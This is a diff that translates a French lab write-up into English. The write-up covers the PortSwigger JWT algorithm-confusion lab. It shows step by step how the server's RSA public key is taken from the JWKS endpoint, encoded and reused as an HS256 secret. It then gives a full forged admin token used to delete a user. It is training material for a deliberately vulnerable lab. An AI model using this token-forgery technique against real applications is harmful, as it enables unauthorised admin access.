@@ -1,32 +1,51 @@
 ---
+description: >-
+  JWT Authentication Bypass via Algorithm Confusion notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: id-card
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# JWT Authentication Bypass via Algorithm Confusion
 
-# Bypass de l’authentification JWT par confusion d’algorithme
-
-### JWT authentication bypass via algorithm confusion
+### JWT Authentication Bypass via Algorithm Confusion
 
 {% embed url="https://portswigger.net/web-security/jwt/algorithm-confusion/lab-jwt-authentication-bypass-via-algorithm-confusion" %}
 
-**Description du laboratoire**
+**Description of lab**
 
-Ce laboratoire utilise un mécanisme de session basé sur JWT.\
-Les jetons sont normalement signés et vérifiés à l’aide d’une paire de clés **RSA** robuste.\
-Cependant, une mauvaise implémentation rend l’application vulnérable à une **confusion d’algorithme**.
+This lab uses a JWT-based session mechanism. \
+Tokens are normally signed and checked using a robust **RSA** key pair. \
+However, a poor implementation makes the application vulnerable to a **confusion of algorithm**.
 
-Objectif :
+Objective:
 
-* Récupérer la clé publique du serveur exposée via un endpoint standard.
-* Utiliser cette clé pour forger un JWT valide permettant l’accès au panneau d’administration `/admin`.
-* Supprimer l’utilisateur **carlos**.
+* Recover the public key from the exposed server via a standard endpoint.
+* Use this key to forge a valid JWT allowing access to the `/admin` administration panel.
+* Delete user **carlos**.
 
-Identifiants fournis :
+Identifier provided:
 
 * **wiener : peter**
 
 **JWT initial**
 
-Le cookie de session contient le JWT suivant :
+The session cookie contains the following JWT:
 
 {% code overflow="wrap" %}
 ```bash
@@ -34,14 +53,14 @@ eyJraWQiOiJkZTU1ZDgzMS1iYzI3LTRiY2EtOTk4My05YTE2YTdiMDhkMmQiLCJhbGciOiJSUzI1NiJ9
 ```
 {% endcode %}
 
-**Récupération de la clé publique**
+**Recovery of Public Key**
 
-La clé publique du serveur est accessible via :
+The public key of the server is accessible via:
 
 * `/.well-known/jwks.json`
 * ou `/jwks.json`
 
-Contenu retourné (JWKS) :
+Returned Content (JWKS):
 
 {% code overflow="wrap" %}
 ```json
@@ -64,7 +83,7 @@ Contenu retourné (JWKS) :
 
 **Modification du payload**
 
-Le payload du JWT est modifié afin d’usurper le compte administrateur :
+The JWT payload is modified to usurp the admin account:
 
 ```json
 {
@@ -74,11 +93,11 @@ Le payload du JWT est modifié afin d’usurper le compte administrateur :
 }
 ```
 
-Création RSA Key
+RSA Key Creation
 
 <figure><img src="../../.gitbook/assets/image (149).png" alt=""><figcaption></figcaption></figure>
 
-Copie, colle fichier jwks.json
+Copy, paste file jwks.json
 
 ```json
 {
@@ -93,11 +112,11 @@ Copie, colle fichier jwks.json
 
 <figure><img src="../../.gitbook/assets/image (150).png" alt="" width="526"><figcaption></figcaption></figure>
 
-**Conversion de la clé publique**
+**Conversion of Public Key**
 
 <figure><img src="../../.gitbook/assets/image (151).png" alt=""><figcaption></figcaption></figure>
 
-La clé publique RSA est convertie au format **PEM** :
+The RSA public key is converted to **PEM** format:
 
 ```bash
 -----BEGIN PUBLIC KEY-----
@@ -114,15 +133,15 @@ oQIDAQAB
 
 <figure><img src="../../.gitbook/assets/image (152).png" alt=""><figcaption></figcaption></figure>
 
-Cette clé est ensuite encodée en **Base64**.
+This key is then encoded in **Base64**.
 
 ```bash
 LS0tLS1CRUdJTiBQVUJMSUMgS0VZLS0tLS0KTUlJQklqQU5CZ2txaGtpRzl3MEJBUUVGQUFPQ0FROEFNSUlCQ2dLQ0FRRUFpUVdqbkRqemVRdnU1dDhZb2VGbwoyMUV6MXhmRUErTDA2QzMxRzJCbXF2WjVjUUtLQjlQRDVaNmM4T3hsaFpEYTloTkxEQUlqaU56WEhmWDBITWV1CnFEajcxRVJncTg3bUlPSndyUE1FYkU2eGxORHNsS2VET0dIaXlwTEs0L2lJSWpuM1dxc1RiOGwyWVhHODl5c2QKdlhJOUhMOTVoa1ZuUUZoNFNySTQ3cHlNWVFlc2JFejJNZFhOVlg0TmN4SFBhR1N0ais5NVpYYTZIUmtyR3BGMApUbHJoRXVyMllpcDFBOW85VkZRZXpnekN1YkVWYXRQeUpldkV5cUMrazZPaERSaGtLVjNQM1dMUDVyWjM0WkUrClVqYkdKUXVobnM4dVY4WGtIQ2xsTExmblNhUGx6YzY0WjZEcnZXUmJyTVl5NCtCK2dBdis4MEdaQlBiTVJCVDIKb1FJREFRQUIKLS0tLS1FTkQgUFVCTElDIEtFWS0tLS0tCg==
 ```
 
-**Création d’une clé symétrique (oct)**
+**Create a symmetrical key (oct)**
 
-La clé publique encodée en Base64 est utilisée comme secret HMAC :
+The public key encoded in Base64 is used as a HMAC secret:
 
 ```json
 {
@@ -136,7 +155,7 @@ La clé publique encodée en Base64 est utilisée comme secret HMAC :
 
 **Confusion d’algorithme**
 
-Le header du JWT est modifié pour forcer l’utilisation de **HS256** :
+The header of the JWT is modified to force the use of **HS256**:
 
 ```json
 {
@@ -145,16 +164,16 @@ Le header du JWT est modifié pour forcer l’utilisation de **HS256** :
 }
 ```
 
-Le serveur utilise alors la clé publique RSA comme secret HMAC, ce qui permet de signer un JWT accepté comme valide.
+The server then uses the RSA public key as HMAC secret, which allows you to sign a JWT accepted as valid.
 
 <figure><img src="../../.gitbook/assets/image (154).png" alt=""><figcaption></figcaption></figure>
 
-**JWT final forgé**
+** Final forged JWT**
 
 ```bash
 eyJraWQiOiJkZTU1ZDgzMS1iYzI3LTRiY2EtOTk4My05YTE2YTdiMDhkMmQiLCJhbGciOiJIUzI1NiJ9.eyJpc3MiOiJwb3J0c3dpZ2dlciIsImV4cCI6MTc2NzU1MTQ3MCwic3ViIjoiYWRtaW5pc3RyYXRvciJ9._5C_qAZINXvvykAGhPVxUrWNxzyFnjsI49lONaKnk3A
 ```
 
-Ce jeton donne accès au panneau d’administration, permettant de finaliser le laboratoire en supprimant l’utilisateur **carlos**.
+This token gives access to the administration panel, allowing to finalize the lab by removing user **carlos**.
 
 <figure><img src="../../.gitbook/assets/image (155).png" alt=""><figcaption></figcaption></figure>
